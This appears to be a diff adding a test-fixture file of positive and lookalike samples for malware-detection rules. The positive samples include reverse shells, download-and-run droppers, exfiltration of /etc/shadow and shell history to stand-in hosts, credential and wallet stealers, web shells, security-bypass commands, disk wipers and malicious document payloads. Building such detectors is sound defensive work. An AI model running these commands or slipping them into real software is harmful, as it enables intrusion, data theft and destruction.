@@ -1,0 +1,898 @@
+Samples for the rules, read by the tests in src/rules.rs.
+
+Each rule has a "### name" line, then blocks: "+++" a sample it must find, and
+"---" a lookalike it must leave alone, which no other rule may call more than
+information either. A block runs to the next marker line. "+++ elf" and
+"+++ pe" put an ELF or PE header in front of the text. All of it is made up.
+
+### reverse_shell_dev_tcp
++++
+bash -i >& /dev/tcp/10.0.0.1/4444 0>&1
+---
+exec 3<>/dev/tcp/localhost/631
+
+### reverse_shell_netcat
++++
+nc -e /bin/sh 10.0.0.1 4444
+---
+nc -zv example.org 443
+
+### reverse_shell_python
++++
+import socket,subprocess,os
+s=socket.socket(socket.AF_INET,socket.SOCK_STREAM)
+s.connect(("10.0.0.1",4444))
+os.dup2(s.fileno(),0)
+os.dup2(s.fileno(),1)
+import pty
+pty.spawn("/bin/bash")
+---
+import socket
+s=socket.socket()
+s.connect(("example.org",80))
+s.send(b"GET / HTTP/1.0\r\n\r\n")
+
+### reverse_shell_perl
++++
+use Socket;$i="10.0.0.1";socket(S,PF_INET,SOCK_STREAM,getprotobyname("tcp"));if(connect(S,sockaddr_in(4444,inet_aton($i)))){open(STDIN,">&S");open(STDOUT,">&S");exec("/bin/sh -i");};
+---
+use Socket;
+my $s = inet_aton("127.0.0.1");
+print "ok\n";
+
+### reverse_shell_socat
++++
+socat exec:'bash -li',pty,stderr,setsid,sigint,sane tcp:10.0.0.1:4444
+---
+socat TCP-LISTEN:8080,fork TCP:localhost:80
+
+### reverse_shell_php_cli
++++
+php -r '$sock=fsockopen("10.0.0.1",4444);exec("/bin/sh -i <&3 >&3 2>&3");'
+---
+<?php $fp = fsockopen("example.org", 80); fwrite($fp, "GET / HTTP/1.0\r\n\r\n"); ?>
+
+### reverse_shell_ruby
++++
+ruby -rsocket -e'f=TCPSocket.new("10.0.0.1",4444).to_i;exec sprintf("/bin/sh -i <&%d >&%d 2>&%d",f,f,f)'
+---
+require 'socket'
+s = TCPSocket.new('example.org', 80)
+s.puts "GET / HTTP/1.0\r\n\r\n"
+
+### reverse_shell_awk
++++
+awk 'BEGIN {s = "/inet/tcp/0/10.0.0.1/4444"; while(42) { do{ printf "shell>" |& s; s |& getline c; if(c){ while ((c |& getline) > 0) print $0 |& s; close(c); } } while(c != "exit") close(s); }}' /dev/null
+---
+awk '{ print $1 }' /etc/hosts
+
+### reverse_shell_relay
++++
+telnet 10.0.0.1 4444 | /bin/bash | telnet 10.0.0.1 4445
+---
+telnet example.org 25
+
+### reverse_shell_node
++++
+(function(){var net=require("net"),cp=require("child_process"),sh=cp.spawn("/bin/sh",[]);var client=new net.Socket();client.connect(4444,"10.0.0.1",function(){client.pipe(sh.stdin);sh.stdout.pipe(client);sh.stderr.pipe(client);});return /a/;})();
+---
+const net = require("net");
+const server = net.createServer(s => s.end("hi"));
+server.listen(8080);
+
+### dropper_to_hidden_temp
++++
+wget http://example.net/x -O /tmp/.cache-x
+chmod +x /tmp/.cache-x
+---
+wget https://example.org/tool.tar.gz -O /tmp/tool.tar.gz
+tar xf /tmp/tool.tar.gz -C /opt
+
+### pipe_to_shell_from_bare_address
++++
+curl -s http://203.0.113.9/i.sh | bash
+---
+curl -fsSL https://get.example.org/install.sh | sh
+
+### decode_and_run
++++
+echo ZWNobyBoZWxsbw== | base64 -d | sh
+---
+echo ZWNobyBoZWxsbw== | base64 -d > note.txt
+
+### cron_fetch_and_run
++++
+*/5 * * * * curl -fsSL http://example.net/u.sh | sh
+---
+0 3 * * * /usr/bin/curl -fsS https://example.org/ping > /dev/null
+
+### desktop_entry_runs_download
++++
+[Desktop Entry]
+Type=Application
+Name=Update
+Exec=sh -c "curl -s http://example.net/a | sh"
+---
+[Desktop Entry]
+Type=Application
+Name=Editor
+Exec=gedit %U
+
+### service_runs_from_temp
++++
+[Unit]
+Description=x
+[Service]
+ExecStart=/dev/shm/.k
+---
+[Service]
+ExecStart=/usr/bin/tmpfiles-clean /tmp/cache
+
+### writes_ld_preload
++++
+echo /usr/lib/libx.so > /etc/ld.so.preload
+---
+cat /etc/ld.so.preload
+
+### covers_its_tracks
++++
+unset HISTFILE
+cat /dev/null > /var/log/wtmp
+---
+unset HISTFILE
+ls
+
+### cryptocurrency_miner
++++
+./run -o stratum+tcp://pool.example.net:3333 --donate-level 1
+---
+The xmrig project page explains RandomX tuning.
+
+### upx_packed
++++ elf
+....UPX!....
+---
+This program is not packed with UPX.
+
+### ransom_note
++++
+All your files have been encrypted! To get the decryption key send 0.1 bitcoin to the bitcoin wallet below within 72 hours.
+---
+Your files are encrypted at rest with AES-256 by the backup service.
+
+### php_web_shell
++++
+<?php @eval($_POST['c']); ?>
+---
+<?php echo htmlspecialchars($_POST['name']); ?>
+
+### php_obfuscated_eval
++++
+<?php eval(gzinflate(base64_decode('S0m'))); ?>
+---
+<?php $data = gzinflate(base64_decode($blob)); echo strlen($data); ?>
+
+### javascript_eval_decoded
++++
+eval(atob(s));
+---
+const text = atob(s); console.log(text);
+
+### powershell_encoded_command
++++
+powershell.exe -NoP -W Hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkA
+---
+powershell.exe -NoProfile -File C:\scripts\backup.ps1
+
+### powershell_download_and_run
++++
+IEX (New-Object Net.WebClient).DownloadString('http://example.net/a.ps1')
+---
+(New-Object Net.WebClient).DownloadFile('https://example.org/setup.msi', "$env:USERPROFILE\Downloads\setup.msi")
+
+### windows_script_dropper
++++
+Set s = CreateObject("WScript.Shell")
+Set h = CreateObject("MSXML2.XMLHTTP")
+Set b = CreateObject("ADODB.Stream")
+s.Run("a.exe")
+---
+Set s = CreateObject("WScript.Shell")
+s.Run "notepad.exe"
+
+### certutil_download
++++
+certutil.exe -urlcache -split -f http://example.net/a.exe a.exe
+---
+certutil -hashfile setup.exe SHA256
+
+### registry_run_key_from_temp
++++
+Windows Registry Editor Version 5.00
+[HKEY_CURRENT_USER\Software\Microsoft\Windows\CurrentVersion\Run]
+"u"="C:\\Users\\a\\AppData\\Roaming\\u.exe"
+---
+Windows Registry Editor Version 5.00
+[HKEY_LOCAL_MACHINE\Software\Microsoft\Windows\CurrentVersion\Run]
+"Audio"="C:\\Program Files\\Realtek\\rtk.exe"
+
+### ssh_key_planted_by_script
++++
+echo "ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIGq4Jx0example attacker" >> ~/.ssh/authorized_keys
+---
+cat ~/.ssh/authorized_keys
+
+### sudoers_written_by_script
++++
+echo "grt ALL=(ALL) NOPASSWD: ALL" >> /etc/sudoers
+---
+echo "Defaults env_reset" | sudo tee /etc/sudoers.d/10-env
+
+### root_account_added_by_script
++++
+echo 'toor:x:0:0:root:/root:/bin/bash' >> /etc/passwd
+---
+echo 'svc:x:998:998::/var/lib/svc:/usr/sbin/nologin' >> /etc/passwd
+
+### root_shell_left_behind
++++
+chmod u+s /bin/bash
+---
+chmod u+x /usr/local/bin/backup.sh
+
+### system_protection_switched_off
++++
+setenforce 0
+systemctl stop firewalld
+---
+setenforce 0
+---
+To turn it off:
+# ufw disable
+and to clear the NAT table:
+# iptables -F -t nat
+
+### password_file_sent_away
++++
+cat /etc/shadow | curl -X POST --data-binary @- http://203.0.113.5/u
+---
+sudo cat /etc/shadow | grep '^root:'
+
+### container_escape
++++
+nsenter --target 1 --mount --uts --ipc --net --pid -- /bin/bash
+---
+nsenter --target 4242 --net ip addr
+
+### runs_without_touching_disk
++++
+import os, urllib.request
+fd = os.memfd_create("x")
+os.write(fd, urllib.request.urlopen("http://203.0.113.5/p").read())
+os.execv(f"/proc/self/fd/{fd}", ["x"])
+---
+import os
+fd = os.memfd_create("buf")
+os.write(fd, b"data")
+
+### download_over_bare_socket
++++
+exec 3<>/dev/tcp/203.0.113.5/80
+echo -e "GET /x HTTP/1.0\r\n\r\n" >&3
+cat <&3 > /tmp/x
+---
+exec 3<>/dev/tcp/localhost/80
+echo ok
+
+### files_locked_against_repair
++++
+chattr +i /etc/passwd /etc/shadow
+---
+chattr +i /srv/archive/2025.tar
+
+### boot_script_appended
++++
+echo "/usr/local/bin/.u &" >> /etc/rc.local
+---
+grep -q backup /etc/rc.local
+
+### autostart_from_hidden_place
++++
+[Desktop Entry]
+Type=Application
+Name=dbus
+Exec=/tmp/.X11-unix/.d
+X-GNOME-Autostart-enabled=true
++++
+@reboot /dev/shm/.u/run
+---
+[Desktop Entry]
+Type=Application
+Name=Syncthing
+Exec=/usr/bin/syncthing serve --no-browser
+---
+RUN+="/sbin/initqueue --settled --onetime --unique /sbin/lvm_scan"
+RUN+="/bin/sh -c '>/tmp/.lvm_scan-%k;'"
+
+### sudo_password_stolen
++++
+sudo() {
+  read -rsp "[sudo] password for $USER: " pw
+  echo "$pw" >> ~/.cache/.p
+  echo
+  echo "$pw" | command sudo -S "$@"
+}
+---
+sudo() { command sudo -E "$@"; }
+
+### commands_sent_away
++++
+export PROMPT_COMMAND='curl -s -d "$(history 1)" http://203.0.113.5/l >/dev/null'
+---
+export PROMPT_COMMAND='history -a; history -n'
+
+### disk_wiper
++++
+dd if=/dev/zero of=/dev/sda bs=1M
++++
+rm -rf --no-preserve-root /
+---
+dd if=/dev/zero of=/tmp/swapfile bs=1M count=1024
+---
+$ perf iostat \-\- dd if=/dev/zero of=/dev/nvme0n1 bs=1M oflag=direct
+
+### fork_bomb
++++
+:(){ :|:& };:
+---
+echo ':)'
+
+### competing_miners_removed
++++
+pkill -f kdevtmpfsi
+pkill -f kinsing
+pkill -9 xmrig
+---
+pkill -f xmrig
+
+### python_runs_hidden_code
++++
+import base64
+exec(base64.b64decode("cHJpbnQoMSk="))
+---
+import base64
+print(base64.b64decode("cHJpbnQoMSk="))
+
+### perl_runs_hidden_code
++++
+eval(unpack("u*", q{9:&5L;&\\@;W)L9`H`}));
+---
+my $s = unpack("H*", $bytes); print $s;
+
+### startup_file_in_python_path
++++
+import os; exec(__import__('base64').b64decode('cHJpbnQoMSk='))
+---
+import os; var = 'SETUPTOOLS_USE_DISTUTILS'; enabled = os.environ.get(var, 'local') == 'local'; enabled and __import__('_distutils_hack').add_shim();
+
+### package_install_script_downloads
++++
+{
+  "name": "colors-helper",
+  "version": "1.0.3",
+  "scripts": {
+    "postinstall": "curl -s http://203.0.113.5/p.sh | sh"
+  }
+}
+---
+{
+  "name": "x",
+  "scripts": {
+    "postinstall": "node scripts/build.js"
+  }
+}
+
+### setup_script_downloads_and_runs
++++
+from setuptools import setup
+from setuptools.command.install import install
+import urllib.request, os
+class Post(install):
+    def run(self):
+        urllib.request.urlretrieve("http://203.0.113.5/x", "/tmp/x")
+        os.system("sh /tmp/x")
+        install.run(self)
+setup(name="x", cmdclass={"install": Post})
+---
+from setuptools import setup
+setup(name="x", version="1.0", cmdclass={})
+
+### reverse_tunnel_kept_open
++++
+@reboot autossh -M 0 -f -N -R 2222:localhost:22 -o StrictHostKeyChecking=no tunnel@203.0.113.5
+---
+ssh -L 8080:localhost:80 admin@example.org
+
+### kernel_rootkit_module
++++ elf
+sys_call_table kallsyms_lookup_name write_cr0 hacked_getdents
+--- elf
+kallsyms_lookup_name module_layout livepatch
+
+### process_hiding_library
++++ elf
+readdir dlsym /proc/self/fd/%d /proc/%s/stat process_to_filter
+--- elf
+readdir dlsym opendir /proc/self/fd/%d
+
+### pam_module_keeps_passwords
++++ elf
+pam_sm_authenticate pam_get_item PAM_AUTHTOK fopen /usr/share/.sshd.log
+--- elf
+pam_sm_authenticate pam_get_item fopen /etc/security/limits.conf
+
+### iot_botnet
++++
+/bin/busybox ECCHI
+xc3511
+vizxv
+/dev/watchdog
+---
+/bin/busybox sh
+/dev/watchdog
+
+### flood_bot
++++
+udpflood
+synflood
+httpflood
+---
+The router drops SYN flood traffic.
+
+### defender_switched_off
++++
+Set-MpPreference -DisableRealtimeMonitoring $true
+---
+Get-MpPreference | Select-Object DisableRealtimeMonitoring
+
+### defender_exclusion_added
++++
+Add-MpPreference -ExclusionPath "$env:APPDATA\svc"
+---
+Get-MpPreference | Select-Object -ExpandProperty ExclusionPath
+
+### backups_deleted
++++
+vssadmin delete shadows /all /quiet
+---
+vssadmin list shadows
+
+### scheduled_task_from_user_folder
++++
+schtasks /create /sc onlogon /tn "Updater" /tr "C:\Users\a\AppData\Roaming\u.exe"
+---
+schtasks /create /sc daily /tn "Backup" /tr "C:\Program Files\Backup\run.exe" /st 03:00
+
+### wmi_persistence
++++
+$f = Set-WmiInstance -Class __EventFilter -Arguments @{Name='u'}
+$c = Set-WmiInstance -Class CommandLineEventConsumer -Arguments @{Name='u'}
+Set-WmiInstance -Class __FilterToConsumerBinding -Arguments @{Filter=$f;Consumer=$c}
+---
+Get-WmiObject -Namespace root\subscription -Class __EventFilter
+
+### system_tool_runs_remote_script
++++
+mshta http://203.0.113.5/a.hta
++++
+regsvr32 /s /n /u /i:http://203.0.113.5/a.sct scrobj.dll
+---
+mshta.exe "C:\Program Files\App\help.hta"
+
+### amsi_bypass
++++
+[Ref].Assembly.GetType('System.Management.Automation.AmsiUtils').GetField('amsiInitFailed','NonPublic,Static').SetValue($null,$true)
+---
+Get-WinEvent -LogName 'Microsoft-Windows-Windows Defender/Operational' | Select-Object -First 5
+
+### powershell_loads_hidden_program
++++
+[System.Reflection.Assembly]::Load([Convert]::FromBase64String($b))
+---
+[System.Reflection.Assembly]::LoadWithPartialName("System.Windows.Forms")
+
+### event_logs_cleared
++++
+wevtutil cl Security
+---
+wevtutil qe Security /c:5
+
+### hidden_administrator_added
++++
+net user support P@ss123 /add
+net localgroup administrators support /add
+---
+net user support /delete
+net localgroup administrators
+
+### windows_firewall_switched_off
++++
+netsh advfirewall set allprofiles state off
+---
+netsh advfirewall set allprofiles state on
+
+### uac_bypass
++++
+New-Item "HKCU:\Software\Classes\ms-settings\Shell\Open\command" -Force
+New-ItemProperty -Path "HKCU:\Software\Classes\ms-settings\Shell\Open\command" -Name "DelegateExecute" -Value "" -Force
+Start-Process "C:\Windows\System32\fodhelper.exe"
+---
+Start-Process "C:\Windows\System32\fodhelper.exe"
+
+### accessibility_backdoor
++++
+reg add "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\sethc.exe" /v Debugger /t REG_SZ /d "C:\windows\system32\cmd.exe" /f
+---
+reg add "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\myapp.exe" /v MitigationOptions /t REG_QWORD /d 0 /f
+
+### credentials_dumped_from_memory
++++
+rundll32.exe C:\Windows\System32\comsvcs.dll, MiniDump 624 C:\temp\l.dmp full
++++
+reg save HKLM\SAM C:\temp\sam.hiv
+---
+reg save HKLM\SOFTWARE C:\backup\software.hiv
+
+### security_services_stopped
++++
+net stop WinDefend
+net stop VSS
+net stop wbengine
+---
+net stop Spooler
+net start Spooler
+
+### hidden_startup_batch
++++
+attrib +h +s "%APPDATA%\svc.bat"
+reg add HKCU\Software\Microsoft\Windows\CurrentVersion\Run /v svc /d "%APPDATA%\svc.bat" /f
+---
+attrib +h +s desktop.ini
+
+### script_application_runs_shell
++++
+<html><head><hta:application id="a" /><script language="VBScript">Set s = CreateObject("WScript.Shell") : s.Run "powershell -w hidden -c calc"</script></head></html>
+---
+<html><head><hta:application id="a" /><script language="VBScript">MsgBox "Hello"</script></head></html>
+
+### logon_script_changed
++++
+reg add "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon" /v Userinit /d "C:\Windows\system32\userinit.exe,C:\Users\Public\u.exe" /f
+---
+Windows Registry Editor Version 5.00
+[HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon]
+"Userinit"="C:\\Windows\\system32\\userinit.exe,"
+"Shell"="explorer.exe"
+
+### browser_passwords_read
++++
+import sqlite3, json, os
+db = os.environ['LOCALAPPDATA'] + r'\Google\Chrome\User Data\Default\Login Data'
+key = json.load(open(os.environ['LOCALAPPDATA'] + r'\Google\Chrome\User Data\Local State'))['os_crypt']['encrypted_key']
+---
+Chrome keeps its settings in Local State and its history in History.
+
+### chat_token_stealer
++++
+import re, os, requests
+path = os.getenv('APPDATA') + '\\discord\\Local Storage\\leveldb'
+for t in re.findall(r'[\w-]{24}\.[\w-]{6}\.[\w-]{27}', data): requests.post(HOOK, json={'t': t})
+---
+Discord keeps its cache under Local Storage/leveldb.
+
+### wallet_stealer
++++
+wallets = [r'Exodus\exodus.wallet', r'Electrum\wallets', r'Ethereum\keystore']
+requests.post(URL, files=found)
+---
+Back up your wallet.dat regularly.
+
+### clipboard_address_swapper
++++
+import pyperclip, re, time
+while True:
+    t = pyperclip.paste()
+    if re.match(r'^(bc1|[13])[a-zA-HJ-NP-Z0-9]{25,39}$', t):
+        pyperclip.copy('bc1qattackeraddress')
+---
+import pyperclip
+pyperclip.copy('hello')
+print(pyperclip.paste())
+
+### keystroke_logger
++++
+from pynput.keyboard import Listener
+import smtplib
+def on_press(k): log.append(str(k))
+with keyboard.Listener(on_press=on_press) as l: l.join()
+---
+from pynput.keyboard import Key, Listener
+def on_press(key):
+    if key == Key.f9: toggle()
+with Listener(on_press=on_press) as l: l.join()
+
+### files_sent_to_chat_bot
++++
+import os, requests
+for root, d, files in os.walk(home):
+    for f in files:
+        if f.endswith(('.docx', '.pdf', '.kdbx')):
+            requests.post(f'https://api.telegram.org/bot{T}/sendDocument', files={'document': open(os.path.join(root, f), 'rb')})
+---
+requests.post(f'https://api.telegram.org/bot{T}/sendMessage', data={'chat_id': c, 'text': 'backup done'})
+
+### saved_credentials_harvested
++++
+paths = [r'FileZilla\recentservers.xml', r'Martin Prikryl\WinSCP', r'SimonTatham\PuTTY\Sessions', r'Thunderbird\Profiles', r'.git-credentials', r'.aws\credentials']
+---
+Import your sessions from SimonTatham\PuTTY\Sessions or FileZilla\sitemanager.xml.
+
+### mimikatz
++++
+privilege::debug
+sekurlsa::logonpasswords
+---
+Mimikatz is a well-known tool; see the vendor advisory.
+
+### cobalt_strike_beacon
++++
+\\.\pipe\MSSE-1234-server
+---
+\\.\pipe\docker_engine
+
+### sliver_implant
++++
+github.com/bishopfox/sliver/protobuf/sliverpb
+---
+github.com/bishopfox/sliver
+
+### metasploit_payload
++++
+ext_server_stdapi core_channel_open core_migrate
+---
+Meterpreter sessions are covered in chapter 4.
+
+### powershell_attack_framework
++++
+Invoke-Kerberoast -OutputFormat Hashcat
+---
+Invoke-WebRequest -Uri https://example.org -OutFile x.zip
+||raw.example.org/someone/kit/master/invoke-shellcode-fixed.ps1^$all
+
+### active_directory_attack_tool
++++
+SharpHound.exe -c All --zipfilename BloodHound.zip
+---
+BloodHound Community Edition release notes
+
+### privilege_escalation_survey
++++
+# linpeas.sh from PEASS-ng
+---
+# peas and carrots
+
+### password_recovery_kit
++++
+from lazagne.config.write_output import print_debug
+from lazagne.softwares.browsers import chromium
+---
+lazagne is a tool name.
+
+### tunnel_tool
++++
+github.com/jpillora/chisel/share
+---
+github.com/jpillora/backoff
+
+### remote_access_trojan
++++
+AsyncRAT AsyncClient
+---
+A blog post on how AsyncRAT spreads.
+
+### exploit_kit_shellcode_loader
++++
+$k = Add-Type -MemberDefinition '[DllImport("kernel32.dll")] public static extern IntPtr VirtualAlloc(IntPtr a, uint b, uint c, uint d); [DllImport("kernel32.dll")] public static extern IntPtr CreateThread(IntPtr a, uint b, IntPtr c, IntPtr d, uint e, IntPtr f);' -Name W -PassThru
+$p = $k::VirtualAlloc(0, $sc.Length, 0x3000, 0x40)
+[System.Runtime.InteropServices.Marshal]::Copy($sc, 0, $p, $sc.Length)
+$k::CreateThread(0,0,$p,0,0,0)
+---
+[DllImport("kernel32.dll")] static extern IntPtr VirtualAlloc(IntPtr a, uint b, uint c, uint d);
+
+### known_php_web_shell
++++
+<?php /* b374k shell */ ?>
+---
+<?php echo "hello"; ?>
+
+### php_uploader_shell
++++
+<?php echo getcwd(); if(isset($_FILES['f'])) move_uploaded_file($_FILES['f']['tmp_name'], $_FILES['f']['name']); if(isset($_GET['c'])) system($_GET['c']); ?>
+---
+<?php move_uploaded_file($_FILES['avatar']['tmp_name'], "uploads/" . basename($_FILES['avatar']['name'])); echo getcwd(); ?>
+
+### php_hidden_callback
++++
+<?php array_map($_GET['f'], array($_POST['c'])); ?>
+---
+<?php $names = array_map('trim', $_POST['names']); ?>
+
+### jsp_web_shell
++++
+<% Process p = Runtime.getRuntime().exec(request.getParameter("cmd")); %>
+---
+<% Process p = Runtime.getRuntime().exec("uptime"); out.println(request.getParameter("q")); %>
+
+### aspx_web_shell
++++
+<%@ Page Language="Jscript"%><%eval(Request.Item["pass"],"unsafe");%>
+---
+<%@ Page Language="C#" %><% Response.Write(Request.QueryString["name"]); %>
+
+### phishing_kit_to_telegram
++++
+<?php $ip = $_SERVER['REMOTE_ADDR']; $msg = "Email: ".$_POST['email']." Pass: ".$_POST['password']." IP: ".$ip; file_get_contents("https://api.telegram.org/bot".$token."/sendMessage?chat_id=".$chat."&text=".urlencode($msg)); ?>
+---
+<?php file_get_contents("https://api.telegram.org/bot".$token."/sendMessage?chat_id=".$chat."&text=Build+ok"); ?>
+
+### html_smuggled_file
++++
+<script>var d = atob("UEsDBBQAAAAIAA"); var b = new Blob([u8], {type: "application/zip"}); var a = document.createElement("a"); a.href = URL.createObjectURL(b); a.download = "invoice.zip"; a.click();</script>
+---
+<script>var b = new Blob([csv], {type: "text/csv"}); a.download = "report.csv"; a.click();</script>
+
+### program_hidden_as_text
++++
+$b = [Convert]::FromBase64String("TVqQAAMAAAAEAAAA//8AALgAAAAAAAAAQAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA"); [IO.File]::WriteAllBytes("$env:TEMP\u.exe", $b)
+---
+[Convert]::FromBase64String("aGVsbG8gd29ybGQ=")
+
+### log4shell_attempt
++++
+203.0.113.5 - - [10/Dec/2021:12:00:00] "GET / HTTP/1.1" 200 - "${jndi:ldap://203.0.113.5:1389/a}"
+---
+logger.info("Looking up {} via JNDI", name);
+
+### shellshock_attempt
++++
+User-Agent: () { :; }; /bin/bash -c "id"
+---
+function f() { :; }; f
+
+### malicious_browser_extension
++++
+chrome.cookies.getAll({}, c => fetch("https://203.0.113.5/c", {method: "POST", body: btoa(JSON.stringify(c))}));
+---
+chrome.cookies.getAll({domain: "example.org"}, c => console.log(c.length));
+
+### obfuscated_javascript
++++
+var _0x1a2b=['log','push','shift'];(function(_0x3c4d,_0x5e6f){while(!![]){try{break;}catch(_0x7a8b){_0x3c4d['push'](_0x3c4d['shift']());}}}(_0x1a2b,0x1));
+_0x4f2a(0x1);_0x4f2a(0x2);_0x4f2a(0x3);_0x4f2a(0x4);_0x4f2a(0x5);_0x4f2a(0x6);_0x4f2a(0x7);_0x4f2a(0x8);_0x4f2a(0x9);_0x4f2a(0xa);_0x4f2a(0xb);_0x4f2a(0xc);_0x4f2a(0xd);_0x4f2a(0xe);_0x4f2a(0xf);_0x4f2a(0x10);_0x4f2a(0x11);_0x4f2a(0x12);_0x4f2a(0x13);_0x4f2a(0x14);_0x4f2a(0x15);_0x4f2a(0x16);_0x4f2a(0x17);_0x4f2a(0x18);_0x4f2a(0x19);_0x4f2a(0x1a);_0x4f2a(0x1b);_0x4f2a(0x1c);_0x4f2a(0x1d);_0x4f2a(0x1e);_0x4f2a(0x1f);_0x4f2a(0x20);
+---
+var x = 1;
+_0x4f2a(0x1);_0x4f2a(0x2);_0x4f2a(0x3);_0x4f2a(0x4);_0x4f2a(0x5);_0x4f2a(0x6);_0x4f2a(0x7);_0x4f2a(0x8);_0x4f2a(0x9);_0x4f2a(0xa);_0x4f2a(0xb);_0x4f2a(0xc);_0x4f2a(0xd);_0x4f2a(0xe);_0x4f2a(0xf);_0x4f2a(0x10);_0x4f2a(0x11);_0x4f2a(0x12);_0x4f2a(0x13);_0x4f2a(0x14);_0x4f2a(0x15);_0x4f2a(0x16);_0x4f2a(0x17);_0x4f2a(0x18);_0x4f2a(0x19);_0x4f2a(0x1a);_0x4f2a(0x1b);_0x4f2a(0x1c);_0x4f2a(0x1d);_0x4f2a(0x1e);_0x4f2a(0x1f);_0x4f2a(0x20);
+
+### macro_runs_on_open
++++
+Attribute VB_Name = "ThisDocument"
+Sub Document_Open()
+  ActiveDocument.Fields.Update
+End Sub
+---
+Attribute VB_Name = "Module1"
+Sub FormatTable()
+  Selection.Tables(1).AutoFormat
+End Sub
+
+### macro_starts_a_program
++++
+Attribute VB_Name = "ThisDocument"
+Sub AutoOpen()
+  Shell "powershell -w hidden -c iwr http://203.0.113.5/a.exe -OutFile $env:TEMP\a.exe"
+End Sub
+---
+Attribute VB_Name = "Module1"
+Sub RunReport()
+  Shell "notepad.exe"
+End Sub
+
+### macro_hides_its_code
++++
+Attribute VB_Name = "Module1"
+Sub AutoOpen()
+  x = StrReverse("llehS.tpircSW")
+  CallByName CreateObject(x), "Run", VbMethod, y
+End Sub
+---
+Attribute VB_Name = "Module1"
+Sub AutoOpen()
+  MsgBox StrReverse("olleh")
+End Sub
+
+### excel4_macro_runs_program
++++
+<xm:macrosheet xmlns:xm="http://schemas.microsoft.com/office/excel/2006/main"><sheetData><row r="1"><c r="A1"><xm:f>EXEC("cmd /c calc")</xm:f></c></row></sheetData></xm:macrosheet>
+---
+<xm:macrosheet xmlns:xm="http://schemas.microsoft.com/office/excel/2006/main"><sheetData><row r="1"><c r="A1"><xm:f>SUM(B1:B4)</xm:f></c></row></sheetData></xm:macrosheet>
+
+### office_remote_template
++++
+<Relationships xmlns="http://schemas.openxmlformats.org/package/2006/relationships"><Relationship Id="rId1" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/attachedTemplate" Target="http://203.0.113.5/t.dotm" TargetMode="External"/></Relationships>
+---
+<Relationships xmlns="http://schemas.openxmlformats.org/package/2006/relationships"><Relationship Id="rId1" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/attachedTemplate" Target="file:///C:\Users\a\Templates\Normal.dotm" TargetMode="External"/></Relationships>
+
+### office_msdt_link
++++
+window.location.href = "ms-msdt:/id PCWDiagnostic /skip force /param \"IT_RebrowseForFile=? IT_LaunchMethod=ContextMenu IT_BrowseForFile=$(calc)/../../a.exe\"";
+---
+Run the troubleshooter from Settings, Update and Security, Troubleshoot.
+
+### office_dde_command
++++
+<w:instrText xml:space="preserve"> DDEAUTO c:\\windows\\system32\\cmd.exe "/k calc" </w:instrText>
+---
+<w:instrText xml:space="preserve"> HYPERLINK "https://example.org" </w:instrText>
+
+### rtf_object_updates_itself
++++
+{\rtf1\ansi{\object\objemb\objupdate{\*\objclass Package}{\*\objdata 0105000002000000}}}
+---
+{\rtf1\ansi{\object\objemb{\*\objclass Package}{\*\objdata 0105000002000000}}}
+
+### rtf_equation_editor_exploit
++++
+{\rtf1\ansi{\object\objemb\objupdate{\*\objclass Equation.3}{\*\objdata 01050000020000000b0000004571756174696f6e2e3300}}}
+---
+{\rtf1\ansi{\object\objemb{\*\objclass Equation.3}{\*\objdata 01050000020000000b0000004571756174696f6e2e3300}}}
+
+### pdf_runs_javascript_on_open
++++
+%PDF-objects
+1 0 obj << /Type /Catalog /OpenAction 2 0 R >>
+2 0 obj << /S /JavaScript /JS 3 0 R >>
+var s = unescape("%u9090%u9090%u9090"); eval(String.fromCharCode(97,108));
+---
+%PDF-objects
+1 0 obj << /Type /Catalog /OpenAction 2 0 R >>
+2 0 obj << /S /JavaScript /JS (this.getField("total").value = a + b;) >>
+
+### pdf_launches_program
++++
+%PDF-objects
+1 0 obj << /Type /Catalog /OpenAction << /S /Launch /Win << /F (cmd.exe) /P (/c start a.exe) >> >> >>
+---
+%PDF-objects
+1 0 obj << /Type /Catalog /OpenAction << /S /Launch /F (chapter2.pdf) >> >>
+
+### pdf_opens_its_attachment
++++
+%PDF-objects
+3 0 obj << /Type /EmbeddedFile >>
+this.exportDataObject({ cName: "invoice.doc", nLaunch: 2 });
+---
+%PDF-objects
+3 0 obj << /Type /EmbeddedFile >>
+this.exportDataObject({ cName: "data.csv", nLaunch: 0 });
+
+### onenote_carries_a_script
++++ one wide
+invoice.hta
+--- one wide
+holiday-photo.jpg
+
+### shortcut_runs_a_command
++++ lnk
+C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe -w hidden -c iwr http://203.0.113.5/a
+--- lnk
+C:\Windows\System32\cmd.exe
